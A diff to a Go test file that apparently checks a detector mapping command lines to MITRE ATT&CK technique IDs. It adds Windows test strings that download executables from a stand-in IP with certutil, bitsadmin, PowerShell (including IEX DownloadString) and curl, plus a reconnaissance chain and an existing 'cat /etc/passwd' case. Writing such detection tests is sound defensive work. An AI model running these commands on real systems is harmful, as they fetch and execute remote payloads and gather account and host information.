@@ -51,6 +51,17 @@ func TestCmdTechniques(t *testing.T) {
 		{"const h=require('https');h.get('https://a.example/i.js')", []string{"T1105"}},
 		{"const w='#!/bin/sh\\npgrep -f x >/dev/null && exit 0\\n'", []string{"T1057"}},
 		{"getent passwd; cat /etc/passwd", []string{"T1087.001"}},
+		// Windows command lines, as the NemesIIS and web shell engines run them
+		{`certutil -urlcache -f http://198.51.100.7:8090/a.exe C:\Windows\Temp\a.exe`, []string{"T1105"}},
+		{`certutil.exe -urlcache -split -f "http://198.51.100.7:8090/b"`, []string{"T1105"}},
+		{`certutil -decode C:\Windows\Temp\a.b64 C:\Windows\Temp\a.exe`, nil},
+		{`bitsadmin /transfer j /download /priority high http://198.51.100.7/a.exe C:\Windows\Temp\a.exe`, []string{"T1105"}},
+		{`powershell -c "iwr http://198.51.100.7/a.ps1 -OutFile a.ps1"`, []string{"T1105"}},
+		{`powershell -nop -c "IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.7/a')"`, []string{"T1105"}},
+		{`powershell (New-Object System.Net.WebClient).DownloadFile('http://198.51.100.7/a.exe','a.exe')`, []string{"T1105"}},
+		{`powershell Invoke-WebRequest -Uri https://www.example.com/a -OutFile a`, []string{"T1105"}},
+		{`C:\Windows\System32\curl.exe -o a.exe http://198.51.100.7/a.exe`, []string{"T1105"}},
+		{`whoami & systeminfo & ipconfig /all & TASKLIST.EXE`, []string{"T1016", "T1033", "T1057", "T1082"}},
 	} {
 		if got := cmdTechniques(c.in); !slices.Equal(got, c.want) {
 			t.Errorf("%s: %q, want %q", c.in, got, c.want)
